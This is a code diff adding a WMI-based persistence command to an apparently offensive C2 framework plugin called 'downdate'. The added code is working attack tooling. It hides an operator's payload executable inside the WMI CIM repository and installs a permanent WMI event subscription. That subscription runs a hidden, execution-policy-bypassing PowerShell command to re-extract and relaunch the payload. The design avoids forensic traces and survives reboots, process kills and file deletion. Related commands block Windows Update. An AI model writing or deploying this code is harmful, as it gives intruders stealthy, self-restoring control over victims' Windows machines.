@@ -244,6 +244,25 @@ Usage:
   downdate spoof --restore --confirm
   downdate lockdown [--soft] [--stop-services] [--dry-run] --confirm
   downdate unlock [--light] [--clear-pending] [--dry-run] --confirm
+  downdate persist --method mof --file LOCAL_PAYLOAD.exe [--name WinModHost] [--interval 60]
+                   [--drop-path C:\\ProgramData\\WinModHost.exe] [--cls CIM_VaultRecord] [--ns root\\cimv2] [--dry-run]
+  downdate persist --method mof status --name WinModHost
+  downdate persist --method mof clean --name WinModHost [--clean-cls] [--remove-drop]
+
+mof persistence (inspired by DEF CON 34 "A Provider for the MOFia" research space + our mofstore BOF):
+  - Payload binary is stored base64-encoded INSIDE the WMI CIM repository (OBJECTS.DATA) under
+    a custom class instance (key = --key or --name), NOT sitting on disk as an EXE at rest.
+    mofcomp compiles the temporary .mof and it is deleted IMMEDIATELY (<1s). No #PRAGMA AUTORECOVER
+    is used, so no deleted path is left in WMI autorecover settings.
+  - Persistence trigger is a PERMANENT WMI event subscription in root\\subscription:
+    __EventFilter (timer on Win32_LocalTime every --interval seconds, default 60) +
+    CommandLineEventConsumer + __FilterToConsumerBinding. Survives reboots on its own.
+  - When triggered, the consumer checks if the payload process is already running; if NOT, it
+    re-extracts the payload straight from the CIM repository to --drop-path and launches it.
+    -> Self-heals after process kill, file deletion from disk, and system reboot.
+  - All store / mofcompile / subscription-status / clean operations run inside the mofstore BOF
+    (InlineExecute, pure C COM IWbemServices + hidden mofcomp pipe) — NO PowerShell on the C2 task
+    line and NO file uploads needed for management.
 
 Presets (stage, default --src auto from WinSxS):
   kernel       ntoskrnl.exe, ci.dll, ntfs.sys, fltmgr.sys (code files, suite-coherent)
@@ -1352,6 +1371,367 @@ def dd_unlock(demonID, *param):
     return _run_bof(demon, label, CMD_UNLOCK, flags, 5, "", "", [], wait=120)
 
 
+# ---------------------------------------------------------------------------
+# `downdate persist --method mof` — WMI CIM repository storage + permanent WMI event subscription
+#
+# Uses our mofstore BOF (mofstore.x64.o) via InlineExecute for every management step:
+#   cmd 1 (STORE)             -> embeds base64 payload into a custom CIM class instance
+#   cmd 3 (LIST) / cmd 2 (READ) -> status of stored payload (size + SHA-256 read from CIM)
+#   cmd 4 (CLEAN)             -> deletes stored CIM instance (or whole custom class with --clean-cls)
+#   cmd 5 (MOFCOMPILE_B64)    -> compiles an inline-generated .mof (subscription filter + consumer +
+#                                binding) into root\subscription via mofcomp and deletes temp .mof
+#   cmd 6 (DELETE_WQL_B64)    -> pure C COM IWbemServices::DeleteInstance by WQL (removes binding,
+#                                filter and consumer from root\subscription — never drops classes)
+#   cmd 7 (SUB_STATUS)        -> pure C COM check of __EventFilter & CommandLineEventConsumer presence
+# ---------------------------------------------------------------------------
+
+MS_CMD_STORE = 1
+MS_CMD_READ = 2
+MS_CMD_LIST = 3
+MS_CMD_CLEAN = 4
+MS_CMD_MOFCOMPILE_B64 = 5
+MS_CMD_DELETE_WQL_B64 = 6
+MS_CMD_SUB_STATUS = 7
+
+
+def _mofstore_bof_path():
+    """Locate mofstore.x64.o relative to downdate or mofstore-bof repo layout."""
+    here = os.path.dirname(os.path.abspath(__file__)) if "__file__" in globals() else _kit_dir()
+    cands = [
+        os.path.join(_kit_dir(), "ObjectFiles", "mofstore.x64.o"),
+        os.path.join(here, "ObjectFiles", "mofstore.x64.o"),
+        os.path.join(here, "dist", "mofstore.x64.o"),
+        os.path.expanduser("~/github/mofstore-bof/dist/mofstore.x64.o"),
+    ]
+    for c in cands:
+        if c and os.path.isfile(c):
+            return os.path.abspath(c)
+    return cands[0]
+
+
+def _run_mofstore(demon, label, cmd_id, flags, ns, cls, key, data_b64="", sha="", size_bytes=0, wait=120):
+    """Execute mofstore BOF non-threaded through Maelstrom InlineExecute and collect raw output.
+
+    Argument order matches go() in mofstore.c exactly:
+      int cmd, int flags, str ns, str cls, str key, str data_b64, str sha256, int size_bytes.
+    """
+    obj = _mofstore_bof_path()
+    if not os.path.isfile(obj):
+        demon.ConsoleWrite(demon.CONSOLE_ERROR, "downdate persist: missing mofstore BOF %s" % obj)
+        return "", ""
+
+    pk = _make_packer()
+    pk.addint(cmd_id)
+    pk.addint(flags)
+    pk.addstr(ns)
+    pk.addstr(cls)
+    pk.addstr(key)
+    pk.addstr(data_b64)
+    pk.addstr(sha)
+    pk.addint(int(size_bytes))
+    buf = pk.getbuffer()
+
+    CTX["script_line"] = label
+    CTX["task_line"] = label
+    CTX["error"] = ""
+    prev_wait = _ctx_get("wait")
+    try:
+        CTX["wait"] = int(wait)
+        TaskID = demon.ConsoleWrite(demon.CONSOLE_TASK, label)
+        demon.InlineExecute(TaskID, "go", obj, buf, False)
+    finally:
+        CTX["wait"] = prev_wait
+
+    res = _ctx_get("last")
+    if res is not None:
+        res = _wait_task_done(res, max_extra_wait_s=max(60, int(wait)))
+    out_text = _concat_bof_outputs(res) if res is not None else ""
+    return out_text, (res or {}).get("state", "unknown") if isinstance(res, dict) else ""
+
+
+def _mof_escape(s):
+    """Escape a Python string for a double-quoted MOF string literal (\\ -> \\\\, " -> \\")."""
+    return str(s).replace("\\", "\\\\").replace('"', '\\"')
+
+
+def _mop_native_line(demonID, line, wait=30):
+    """Send a native Maelstrom command line (e.g. `rm <path>`) through MOP HTTP tasks endpoint."""
+    import http.client
+    import json
+    base = os.environ.get("MAELSTROM_MOP_URL") or "http://127.0.0.1:40157"
+    if "://" not in base:
+        base = "http://" + base
+    u = urlparse(base)
+    tok = _mop_token()
+    headers = {"Content-Type": "application/json"}
+    if tok:
+        headers["Authorization"] = "Bearer " + tok
+    body = json.dumps({"line": line, "confirm": True, "wait": int(wait)})
+    try:
+        if u.scheme == "https":
+            conn = http.client.HTTPSConnection(u.hostname, u.port or 443, timeout=int(wait) + 20)
+        else:
+            conn = http.client.HTTPConnection(u.hostname, u.port or 40157, timeout=int(wait) + 20)
+        conn.request("POST", "/v1/sessions/%s/tasks" % demonID, body=body, headers=headers)
+        resp = conn.getresponse()
+        raw = resp.read().decode("utf-8", "replace")
+        conn.close()
+        return 200 <= resp.status < 300, raw[:300]
+    except Exception as e:
+        return False, str(e)
+
+
+def _mof_persist_build_subscription_mof(name, cmdline, interval, event_ns=r"root\cimv2"):
+    """Build a valid MOF text defining __EventFilter + CommandLineEventConsumer + binding.
+
+    Uses MOF instance aliases ($filter, $consumer) for the binding references — mofcomp resolves
+    them into exact object references for us, avoiding manual path quoting mistakes. No AUTORECOVER
+    pragma on purpose: subscription instances persist in OBJECTS.DATA anyway and we do not want
+    deleted temp .mof paths stored in registry autorecover lists.
+    """
+    ns_str = _mof_escape(event_ns)
+    query = "SELECT * FROM __InstanceModificationEvent WITHIN %d WHERE TargetInstance ISA 'Win32_LocalTime'" % int(interval)
+    lines = [
+        '#pragma namespace ("%s")' % _mof_escape(r"\\.\root\subscription"),
+        "",
+        "instance of __EventFilter as $filter",
+        "{",
+        '    Name = "%s";' % _mof_escape(name),
+        '    EventNamespace = "%s";' % _mof_escape(ns_str.replace("\\\\", "\\")),
+        '    QueryLanguage = "WQL";',
+        '    Query = "%s";' % _mof_escape(query),
+        "};",
+        "",
+        "instance of CommandLineEventConsumer as $consumer",
+        "{",
+        '    Name = "%s";' % _mof_escape(name),
+        '    CommandLineTemplate = "%s";' % _mof_escape(cmdline),
+        "};",
+        "",
+        "instance of __FilterToConsumerBinding as $binding",
+        "{",
+        "    Filter = $filter;",
+        "    Consumer = $consumer;",
+        "};",
+        "",
+    ]
+    return "\n".join(lines)
+
+
+def dd_persist(demonID, *param):
+    """Install / inspect / remove persistence backed by the WMI CIM repository (OBJECTS.DATA)."""
+    demon = Demon(demonID)
+    cfg = _parse_kv(
+        demon, param,
+        {
+            "--status": "status", "--clean": "clean", "--remove-drop": "remove_drop",
+            "--clean-cls": "clean_cls", "--dry-run": "dryrun",
+        },
+        {
+            "--method": "method", "--file": "file", "--name": "name", "--interval": "interval",
+            "--drop-path": "drop_path", "--cls": "cls", "--ns": "ns", "--key": "key",
+            "--proc-name": "proc_name",
+        },
+    )
+    if cfg is None:
+        return False
+
+    method = str(cfg.get("method") or "mof").lower()
+    if method not in ("mof", "mofstore", "wmi"):
+        demon.ConsoleWrite(demon.CONSOLE_ERROR, "downdate persist: supported method is `mof` (got '%s')" % method)
+        return False
+
+    pos_cmds = {str(x).lower() for x in cfg["_pos"]}
+    mode_status = bool(cfg.get("status")) or ("status" in pos_cmds)
+    mode_clean = bool(cfg.get("clean")) or ("clean" in pos_cmds)
+
+    name = str(cfg.get("name") or "WinModHost")
+    ns = str(cfg.get("ns") or r"root\cimv2")
+    cls = str(cfg.get("cls") or "CIM_VaultRecord")
+    key = str(cfg.get("key") or name)
+    drop_path = str(cfg.get("drop_path") or ("C:\\ProgramData\\%s.exe" % name))
+    proc_name = str(cfg.get("proc_name") or os.path.splitext(drop_path.replace("/", "\\").split("\\")[-1])[0])
+
+    # Strict identifier validation prevents breaking MOF/WQL/PowerShell quoting.
+    if not re.match(r"^[A-Za-z0-9_-]{1,64}$", name):
+        demon.ConsoleWrite(demon.CONSOLE_ERROR, "persist: --name must be 1..64 chars of [A-Za-z0-9_-]")
+        return False
+    if not re.match(r"^[A-Za-z0-9_.-]{1,64}$", key):
+        demon.ConsoleWrite(demon.CONSOLE_ERROR, "persist: --key must be 1..64 chars of [A-Za-z0-9_.-]")
+        return False
+    if not re.match(r"^[A-Za-z_][A-Za-z0-9_]{0,127}$", cls):
+        demon.ConsoleWrite(demon.CONSOLE_ERROR, "persist: --cls must be a valid CIM identifier ([A-Za-z_][A-Za-z0-9_]*)")
+        return False
+    if not re.match(r"^[A-Za-z0-9_\\]{1,120}$", ns) or "'" in ns or '"' in ns:
+        demon.ConsoleWrite(demon.CONSOLE_ERROR, "persist: invalid --ns")
+        return False
+    if "'" in drop_path or '"' in drop_path or "'" in proc_name or '"' in proc_name:
+        demon.ConsoleWrite(demon.CONSOLE_ERROR, "persist: --drop-path and --proc-name must not contain quotes")
+        return False
+
+    try:
+        interval = int(cfg.get("interval") or 60)
+    except ValueError:
+        demon.ConsoleWrite(demon.CONSOLE_ERROR, "persist: --interval must be an integer (10..3600)")
+        return False
+    if interval < 10 or interval > 3600:
+        demon.ConsoleWrite(demon.CONSOLE_ERROR, "persist: --interval out of range (10..3600 seconds)")
+        return False
+
+    # --- STATUS mode -------------------------------------------------------
+    if mode_status:
+        s_out, _ = _run_mofstore(demon, "downdate persist status sub", MS_CMD_SUB_STATUS, 0,
+                                 r"root\subscription", cls, name, wait=60)
+        m_sub = re.search(r"SUBSTATUS\t[^\t]+\t(\d+)\t(\d+)", s_out)
+        f_ok = int(m_sub.group(1)) if m_sub else 0
+        c_ok = int(m_sub.group(2)) if m_sub else 0
+        r_out, _ = _run_mofstore(demon, "downdate persist status blob", MS_CMD_READ, 0,
+                                 ns, cls, key, wait=60)
+        m_meta = re.search(r"MOFMETA\t(\d+)\t([0-9a-fA-F]+)", r_out)
+        demon.ConsoleWrite(
+            demon.CONSOLE_INFO,
+            "mof persist status name='%s':\n"
+            "  WMI subscription (root\\subscription): filter=%s consumer=%s\n"
+            "  Stored CIM payload (%s:%s key='%s'): %s" % (
+                name, "PRESENT" if f_ok else "absent", "PRESENT" if c_ok else "absent",
+                ns, cls, key,
+                ("PRESENT size=%s bytes sha256=%s" % (m_meta.group(1), m_meta.group(2))) if m_meta else "absent"
+            ),
+        )
+        return bool(f_ok and c_ok and m_meta)
+
+    # --- CLEAN mode --------------------------------------------------------
+    if mode_clean:
+        wqls = [
+            # Remove binding(s) referencing this filter or consumer (exact reference match).
+            'SELECT __PATH FROM __FilterToConsumerBinding WHERE Filter = \'__EventFilter.Name="%s"\'' % name,
+            'SELECT __PATH FROM __FilterToConsumerBinding WHERE Consumer = \'CommandLineEventConsumer.Name="%s"\'' % name,
+            'SELECT __PATH FROM __EventFilter WHERE Name = "%s"' % name,
+            'SELECT __PATH FROM CommandLineEventConsumer WHERE Name = "%s"' % name,
+        ]
+        total_deleted = 0
+        for i, wql in enumerate(wqls, 1):
+            b64w = base64.b64encode(wql.encode("utf-8")).decode("ascii")
+            out, _ = _run_mofstore(demon, "downdate persist clean sub %d" % i, MS_CMD_DELETE_WQL_B64, 0,
+                                   r"root\subscription", "", "", data_b64=b64w, wait=60)
+            for m in re.finditer(r"DELETE_WQL_B64 done: deleted (\d+) instance\(s\), (\d+) failure\(s\)", out):
+                total_deleted += int(m.group(1))
+            demon.ConsoleWrite(demon.CONSOLE_INFO, "  clean WQL %d/%d: %s" % (
+                i, len(wqls), (out.strip().splitlines() or ["(no output)"])[-1]))
+
+        # Remove stored payload instance from CIM repository (keep class unless --clean-cls).
+        flags = 1 if cfg.get("clean_cls") else 0  # F_CLEAN_ALL = 1 deletes instances + custom class
+        c_out, _ = _run_mofstore(demon, "downdate persist clean blob", MS_CMD_CLEAN, flags,
+                                 ns, cls, key, wait=60)
+        for line in c_out.splitlines():
+            if "CLEAN done" in line or line.startswith("[-]"):
+                demon.ConsoleWrite(demon.CONSOLE_INFO, "  CIM cleanup: " + line)
+
+        # Confirm subscription gone via pure C COM status.
+        s_out, _ = _run_mofstore(demon, "downdate persist verify clean", MS_CMD_SUB_STATUS, 0,
+                                 r"root\subscription", cls, name, wait=60)
+        m_sub = re.search(r"SUBSTATUS\t[^\t]+\t(\d+)\t(\d+)", s_out)
+        f_left = int(m_sub.group(1)) if m_sub else -1
+        c_left = int(m_sub.group(2)) if m_sub else -1
+
+        if cfg.get("remove_drop"):
+            ok_rm, msg_rm = _mop_native_line(demonID, 'rm "%s"' % drop_path, wait=30)
+            demon.ConsoleWrite(demon.CONSOLE_INFO, "  remove on-disk payload %s: %s" % (drop_path, "task sent (ok)" if ok_rm else "failed (%s)" % msg_rm))
+
+        ok = (f_left == 0 and c_left == 0)
+        demon.ConsoleWrite(demon.CONSOLE_INFO if ok else demon.CONSOLE_ERROR,
+                           "downdate persist clean '%s' %s: subscription instances removed, filter_left=%d consumer_left=%d." % (
+                               name, "OK" if ok else "INCOMPLETE", f_left, c_left))
+        return ok
+
+    # --- INSTALL mode ------------------------------------------------------
+    fpath = cfg.get("file")
+    if not fpath:
+        demon.ConsoleWrite(demon.CONSOLE_ERROR,
+                           "downdate persist --method mof requires --file <local_payload.exe> (or --status / --clean --name NAME)")
+        return False
+    fpath = os.path.expanduser(fpath)
+    if not os.path.isfile(fpath):
+        demon.ConsoleWrite(demon.CONSOLE_ERROR, "persist: local payload file not found on operator machine: %s" % fpath)
+        return False
+    raw = open(fpath, "rb").read()
+    if not raw or len(raw) > 4 * 1024 * 1024:
+        demon.ConsoleWrite(demon.CONSOLE_ERROR, "persist: payload size must be 1 byte .. 4 MB (got %d bytes)" % len(raw))
+        return False
+
+    # Consumer command: runs only when payload process is NOT already running (singleton guard).
+    # Uses pure local WMI CIM read -> base64 decode -> write bytes to drop_path -> Start-Process.
+    # Single quotes inside the PowerShell -Command string avoid nested-quote escaping problems.
+    # Named mutex makes the check->extract->launch critical section atomic, preventing duplicate
+    # process spawns when two close WMI timer events fire within milliseconds of each other.
+    ps_cmd = (
+        "powershell -NoProfile -W Hidden -EP Bypass -C \""
+        "$m=New-Object Threading.Mutex($false,'Global\\MofPersist_%s');"
+        "if($m.WaitOne(8000)){try{"
+        "if(-not(Get-Process -Name '%s' -EA 0)){"
+        "$o=Get-CimInstance -Namespace '%s' -ClassName %s | Where-Object {$_.Id -eq '%s'} | Select-Object -First 1;"
+        "if($o){[IO.File]::WriteAllBytes('%s',[Convert]::FromBase64String($o.Data));"
+        "Start-Process -FilePath '%s' -WindowStyle Hidden}}"
+        "}finally{$m.ReleaseMutex()}}\""
+        % (name, proc_name, ns, cls, key, drop_path, drop_path)
+    )
+    mof_text = _mof_persist_build_subscription_mof(name, ps_cmd, interval, event_ns=r"root\cimv2")
+
+    sha = hashlib.sha256(raw).hexdigest()
+    if cfg.get("dryrun"):
+        demon.ConsoleWrite(demon.CONSOLE_INFO,
+                           "downdate persist --method mof DRY-RUN (nothing written):\n"
+                           "  payload: %s (%d bytes, sha256=%s)\n"
+                           "  CIM store location: %s -> class %s key '%s'\n"
+                           "  trigger: __EventFilter every %ds on Win32_LocalTime in root\\subscription\n"
+                           "  drop/exec path: %s (only when process '%s' is not running)\n"
+                           "  consumer command:\n    %s" % (
+                               fpath, len(raw), sha, ns, cls, key, interval, drop_path, proc_name, ps_cmd))
+        return True
+
+    # Step 1: store binary payload in CIM repository (temp .mof compiled & deleted immediately).
+    b64_payload = base64.b64encode(raw).decode("ascii")
+    s_out, _ = _run_mofstore(demon, "downdate persist store payload", MS_CMD_STORE, 0,
+                             ns, cls, key, data_b64=b64_payload, sha=sha, size_bytes=len(raw), wait=120)
+    if "mofcomp exit code = 0" not in s_out:
+        demon.ConsoleWrite(demon.CONSOLE_ERROR,
+                           "downdate persist: CIM payload store FAILED:\n%s" % s_out[-1500:])
+        return False
+    demon.ConsoleWrite(demon.CONSOLE_INFO,
+                       "mof persist [1/3] payload stored in CIM repository: %s:%s key='%s' (%d bytes, sha256=%s)" % (
+                           ns, cls, key, len(raw), sha))
+
+    # Step 2: compile permanent WMI event subscription in root\subscription via inline MOF.
+    mof_b64 = base64.b64encode(mof_text.encode("utf-8")).decode("ascii")
+    m_out, _ = _run_mofstore(demon, "downdate persist install sub", MS_CMD_MOFCOMPILE_B64, 0,
+                             r"root\subscription", "", "", data_b64=mof_b64, wait=120)
+    if "mofcomp exit code = 0" not in m_out:
+        demon.ConsoleWrite(demon.CONSOLE_ERROR,
+                           "downdate persist: subscription MOF compile FAILED (payload stored, subscription NOT created):\n%s" % m_out[-1500:])
+        return False
+    demon.ConsoleWrite(demon.CONSOLE_INFO,
+                       "mof persist [2/3] permanent WMI event subscription compiled (temp .mof deleted, no AUTORECOVER).")
+
+    # Step 3: confirm subscription + stored blob presence via C COM (no PowerShell).
+    s_out2, _ = _run_mofstore(demon, "downdate persist verify sub", MS_CMD_SUB_STATUS, 0,
+                              r"root\subscription", cls, name, wait=60)
+    m_sub = re.search(r"SUBSTATUS\t[^\t]+\t(\d+)\t(\d+)", s_out2)
+    ok_sub = bool(m_sub and m_sub.group(1) == "1" and m_sub.group(2) == "1")
+    demon.ConsoleWrite(
+        demon.CONSOLE_INFO if ok_sub else demon.CONSOLE_ERROR,
+        "mof persist [3/3] verify subscription filter=%s consumer=%s -> %s\n"
+        "  Persistence ACTIVE: payload lives in OBJECTS.DATA; re-extracts to %s and starts within ~%ds "
+        "whenever process '%s' is not running (survives reboot, process kill and file deletion).\n"
+        "  Check:   downdate persist --method mof status --name %s\n"
+        "  Remove:  downdate persist --method mof clean --name %s%s" % (
+            (m_sub.group(1) if m_sub else "?"), (m_sub.group(2) if m_sub else "?"),
+            "OK" if ok_sub else "CHECK MANUALLY",
+            drop_path, interval, proc_name, name, name,
+            " --clean-cls --remove-drop" if True else "")
+    )
+    return ok_sub
+
+
 def dd_help(demonID, *_param):
     demon = Demon(demonID)
     demon.ConsoleWrite(demon.CONSOLE_INFO, HELP_TEXT)
@@ -1372,6 +1752,7 @@ def downdate_main(demonID, *param):
         "spoof": dd_spoof, "setver": dd_spoof,
         "lockdown": dd_lockdown, "lock": dd_lockdown,
         "unlock": dd_unlock, "unl": dd_unlock,
+        "persist": dd_persist, "persistence": dd_persist,
         "help": dd_help, "-h": dd_help, "--help": dd_help,
     }
     fn = table.get(sub)
@@ -1407,6 +1788,10 @@ RegisterCommand(dd_spoof, "downdate", "spoof",
                 0, "(--build NUM --ubr NUM | --restore) [--dry-run] --confirm", "downdate spoof --build 22621 --ubr 3155 --dry-run")
 RegisterCommand(dd_presets, "downdate", "presets", "List built-in stage and collect presets", 0, "", "")
 RegisterCommand(dd_help, "downdate", "help", "Show downdate help", 0, "", "")
+RegisterCommand(dd_persist, "downdate", "persist",
+                "WMI CIM repository payload persistence (OBJECTS.DATA storage + permanent WMI event subscription, self-healing)",
+                0, "--method mof (--file LOCAL.exe [--name N] [--interval S] [--drop-path P]) | status --name N | clean --name N [--clean-cls] [--remove-drop]",
+                "downdate persist --method mof --file ./payload.exe --name WinModHost --confirm")
 RegisterCommand(dd_lockdown, "downdate", "lockdown",
                 "Strongly block Windows Update (Start=4 + ACL Deny on service keys + policies + stop)",
                 0, "[--soft] [--dry-run] --confirm", "downdate lockdown --confirm")
